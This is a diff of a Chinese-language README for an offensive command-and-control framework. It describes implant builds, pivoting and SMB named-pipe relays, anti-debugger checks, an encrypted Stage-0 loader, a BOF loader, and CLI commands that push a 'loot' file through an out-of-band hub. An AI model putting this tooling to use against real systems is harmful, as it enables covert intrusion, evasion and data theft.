@@ -24,7 +24,7 @@ CyberStrike 是 `Docs/` 中设计的下一代人机协同 C2 的实现工程。�
   - Workhorse Linux 植入体：`whoami` / `hostname` / `ps` / `ls` / `cat`，
     原生系统调用、结构化 Protobuf 回执、ExecutedTaskRing 雏形。
   - `tests/e2e` 真实拉起三个二进制验证上线、任务、Trace、事件与杀进程重启恢复。
-- **M2（核心 P0 闭环完成；原生 C/ASM Ghost 与部分扩展待补）**：
+- **M2（完成；原生 Stage-0 为实验原型，边界见下）**：
   - L3 Pivot 多路复用 + `c2ctl socks` 本地 SOCKS5（gRPC Tunnel → PIVOT 帧 →
     植入体原生 connect），支持半关闭与有界队列，活跃代理时轮询升档到 50ms。
   - `c2ctl build`：单次载荷密钥、Kill-Date、`-ldflags` 内嵌配置编译 Workhorse，
@@ -32,29 +32,52 @@ CyberStrike 是 `Docs/` 中设计的下一代人机协同 C2 的实现工程。�
   - `linux.upload` / `linux.rm`、footprint 台账、`cleanup plan/run` 自动核销；
     `implant revoke` 吊销密钥并立即丢弃现存 transport；`sessions close`。
   - `c2ctl download` / `c2ctl upload`：按 64KiB 分片、`.part` + 状态文件断点续传、
-    可选速率限制；下载大分片经 Blob 卸载后用 `artifact get` 取回。
+    可选速率限制；下载大分片经 Blob 卸载后用 `artifact get` 取回。续传状态记录
+    位图 SACK（`BlobAck.sack_bitmap`/`chunk_size`/`total_chunks`），重传只补
+    缺失分片，同时兼容旧 `offset` 状态文件。
   - 分片上传：`linux.upload_chunk`（按 offset 写、truncate、AT_LEAST_ONCE 可重试）
     与 footprint 去重，一个目标路径只产生一条待清理足迹。
-  - P2P 中继：`linux.p2p_listen` 父节点监听 TCP 并原样转发到 Teamserver；
-    `c2ctl build --server-url` 构建指向父节点的子载荷，子节点经父节点完成
+  - OOB 旁路（`internal/oob`、`c2ctl oob serve/offer/put/get`）：分片在客户端以
+    XChaCha20-Poly1305 加密，AAD 绑定 `transferID|chunkIndex`；token 受限的
+    OOB Hub 只接触密文，支持 TTL 过期与远端 burn；出站被阻断时返回已上传块
+    位图，供 SACK 回退。
+  - P2P 中继：`linux.p2p_listen` 支持三种传输——`transport=tcp`（原样 TCP
+    转发到 `target`）、`transport=relay`（L3 隔离中继：父节点在本地接收子
+    节点的 HTTP 载体请求，封装为 `FRAME_TYPE_RELAY` 经已认证轮询通道交给
+    Teamserver 处理）和 `transport=smb`（Windows SMB Named Pipe，
+    `\\.\pipe\<name>`）。子载荷用 `c2ctl build --server-url http://<parent>`
+    或 Windows 下 `--server-url pipe://<name>` 指向父节点，经父节点完成
     Noise_IK 上线、轮询与任务执行。
+  - L3 信用窗口流控：`PivotCredit` 帧管理每流信用，初始窗口 64 KiB、
+    16 KiB 分片；父节点写端或 Teamserver 消费端归还 credit，额度不足时阻塞，
+    并保留全局出站上限。
   - `linux.bof`：x86-64 COFF 解析、节加载、重定位、可执行内存与 MS x64 ABI
     调用（linux/amd64）。
   - Windows 平台与 Ghost 档：Windows 主机信息、`whoami`/`ls`/`ps`/`cat`/
     upload/rm；`c2ctl build --goos windows --goarch amd64 --ghost` 构建
-    `-tags ghost` 的裁剪档，不编译 Pivot/P2P 引擎（当前与 Workhorse 共享 Go
-    内核；原生 C/ASM Stage-0 与对抗层尚未实现）。
+    `-tags ghost` 的裁剪档，不编译 Pivot/P2P 引擎。Go Ghost 档启动前做调试器
+    预检（`IsDebuggerPresent` / `CheckRemoteDebuggerPresent`），休眠切分为
+    小片并清理临时缓冲。另有原生 C Stage-0 实验原型
+    `implant/ghost/stage0/stage0.c`（环境门控、BCrypt AES-256-GCM 解密、
+    RW→RX W^X 调用与擦除），由 `scripts/build-ghost-stage0.sh` 用 mingw-w64
+    构建，`TestM2GhostStage0NativeLoader` 在 Wine 下用 x64 汇编 Stage-1 存根
+    验证解密执行与篡改拒绝。该原型以“密封 PIC blob + 密钥十六进制参数”运行，
+    尚未接入 `c2ctl build` 流水线，也未实现完整 Ekko/Foliage 定时器睡眠加密。
   - Windows COFF/BOF：VirtualAlloc 分节加载、重定位、`__imp_` 导入槽与
     `DLL$Func` 动态解析（`KERNEL32$...` 等）；Beacon API 兼容子集
     （DataParse/DataInt/DataShort/DataLength/DataExtract/DataPtr、
-    FormatAlloc/Reset/Free/Append/Printf/ToString/Int、
-    BeaconPrintf/BeaconOutput/IsAdmin、token 桩与 toWideChar）；`BofResult`
-    回传输出；`c2ctl bof` 支持 `--arg s:/z:/b:/i:/S:` 参数打包。
-  - e2e 覆盖以上全流程，不启动 `agentd`、不配置 LLM；Windows 分支在本地
-    rootless Wine 下验证（无 Wine 时自动跳过）。
-- **M2 剩余项**：原生 C/ASM Windows Ghost Stage-0 与对抗/睡眠混淆层；更完整的
-  Beacon API/WinAPI BOF 兼容面；基于 L3 RELAY 的隔离 P2P / SMB Named Pipe；
-  完整信用窗口流控；OOB 旁路与位图 SACK。
+    FormatAlloc/Reset/Free/Append/Printf/ToString/Int、BeaconPrintf/
+    BeaconOutput/BeaconIsAdmin、BeaconAddValue/GetValue/RemoveValue、
+    BeaconGetSpawnTo/GetCustomUserData、token 与 spawn/inject 桩、
+    toWideChar）；`BofResult` 回传输出；`c2ctl bof` 支持
+    `--arg s:/z:/b:/i:/S:` 参数打包。
+  - e2e 覆盖以上全流程（含 M2 剩余项：`TestM2CreditFlowAndL3Relay`、
+    `TestM2WindowsNamedPipeP2P`、`TestM2OOBCLIEncryptedRoundTrip`、
+    `TestM2GhostStage0NativeLoader`），不启动 `agentd`、不配置 LLM；Windows
+    分支在本地 rootless Wine 下验证（无 Wine 时自动跳过）。
+  - M2 边界：BOF/Beacon API 是兼容子集而非 Cobalt Strike 全集；Go Ghost 档未做
+    全代码段睡眠加密；原生 Stage-0 仍为实验原型；OOB 为独立 Hub/CLI 数据面，
+    尚未与任务引擎自动切换。
 - **M3（核心边缘前置闭环完成；管理面 mTLS 强制与部分基建编排待补）**：
   - 边缘网关 `edge/gateway`（无状态、仅 stderr 日志、内存中保存 Profile 与
     短期缓存）：TLS 上终结 HTTP/1.1、HTTP/2 与 WebSocket；L1 准入含 Host 精确
@@ -303,7 +326,9 @@ internal/wire/          L3 帧确定性编解码与校验
 internal/worldmodel/    世界模型 v1：观测、归并、规范节点/边、图投影
 internal/task/          任务状态机 v1、派发、结果归一化、footprint 生命周期
 internal/gateway/       植入体 HTTP/Noise_IK 网关
-internal/pivot/         服务端 L3 Pivot/SOCKS 隧道流管理
+internal/pivot/         服务端 L3 Pivot/SOCKS/RELAY 流管理、信用窗口流控
+internal/oob/           OOB 加密分片数据面（XChaCha20-Poly1305、Hub/客户端）
+internal/transfer/      分片 SACK 位图、缺失范围与编码
 internal/coffload/      x86-64 COFF 加载器与 MS x64 ABI 调用（Linux/Windows）
 internal/beacon/        Windows Beacon API 兼容子集（BOF 回调）
 internal/envelope/      Argon2id 密钥信封、DEK 管理与数据密封
@@ -330,11 +355,13 @@ internal/harden/        进程硬化（Linux RLIMIT_CORE=0）
 internal/runbook/       M7 五级失陷处置 Runbook 定义
 cmd/{teamserver,c2ctl,agentd,builder,analyzer,analyzer-worker}
                         Teamserver / CLI / AI 运行时与 MCP / 构建工厂 / 解析协调器与 worker
-implant/workhorse/      Linux Workhorse 与 Windows/Ghost Go 构建档
+implant/workhorse/      Linux Workhorse 与 Windows/Ghost Go 构建档（含命名管道/中继）
+implant/ghost/stage0/   原生 C Windows Ghost Stage-0 实验加载器
 implant/abi/            插件 ABI 契约说明
 edge/gateway/           无状态边缘前置二进制（L1 准入/诱饵/mTLS 回源）
 profiles/               结构化 L1 塑形 Profile 示例
 scripts/wine-local.sh   本地用户态 Wine 启动器（Wine 不随仓库分发）
+scripts/build-ghost-stage0.sh  mingw-w64 构建原生 Ghost Stage-0 加载器
 scripts/supply-chain-check.sh  依赖锁哈希/零出网/密钥卫生校验
 deps.lock               go.mod / go.sum 的 SHA-256 依赖锁清单
 tests/e2e/              端到端测试（Linux/Windows/M3/M4/M5/M6/M7）
@@ -413,10 +440,27 @@ go build -o bin/workhorse ./implant/workhorse
 
 ./bin/c2ctl download <session_id> /path/to/large-file --out local.bin --chunk-size 65536
 ./bin/c2ctl upload <session_id> ./local.bin /tmp/remote.bin --chunk-size 65536
+
+# P2P：原始 TCP 转发到 listener，或 L3 RELAY 隔离中继（子载荷直接连父节点）
 ./bin/c2ctl run <session_id> linux.p2p_listen \
   --param listen=127.0.0.1:18080 --param target=127.0.0.1:8080 --wait
 ./bin/c2ctl build --listener <listener_id> --out child.bin --source . \
   --server-url http://127.0.0.1:18080
+./bin/c2ctl run <session_id> linux.p2p_listen \
+  --param listen=127.0.0.1:18081 --param transport=relay --wait
+./bin/c2ctl build --listener <listener_id> --out relay-child.bin --source . \
+  --server-url http://127.0.0.1:18081
+# Windows 会话：SMB Named Pipe 父/子（child 用 --server-url pipe://cs-demo）
+./bin/c2ctl run <session_id> linux.p2p_listen \
+  --param 'listen=\\.\pipe\cs-demo' --param transport=smb --wait
+
+# OOB 加密分片旁路（Hub 仅见密文，get 后远端 burn）
+./bin/c2ctl oob serve --listen 127.0.0.1:9000 --admin-token change-me &
+./bin/c2ctl oob offer --hub http://127.0.0.1:9000 --admin-token change-me \
+  --chunk-count 4 --base-url http://127.0.0.1:9000 --out offer.json --key-out offer.key
+./bin/c2ctl oob put --offer offer.json --key offer.key --file ./loot.bin
+./bin/c2ctl oob get --offer offer.json --key offer.key --out ./restored.bin
+
 ./bin/c2ctl run <session_id> linux.bof \
   --param path=internal/coffload/testdata/bof_demo.o --wait
 ./bin/c2ctl bof <session_id> tests/e2e/testdata/bof_beacon_demo.o \
@@ -707,6 +751,10 @@ x86_64-w64-mingw32-gcc -c -O2 -fno-stack-protector \
 
 # Windows Wine 端到端（未安装本地 Wine 时测试自动 skip）
 go test ./tests/e2e -run TestWindowsGhostBOF -v
+
+# 原生 C Ghost Stage-0 加载器构建与 Wine 验证
+./scripts/build-ghost-stage0.sh /tmp/stage0.exe
+go test ./tests/e2e -run 'TestM2WindowsNamedPipeP2P|TestM2GhostStage0NativeLoader' -v
 ```
 
 `linux/amd64` 的 `linux.bof` 不依赖 Wine。
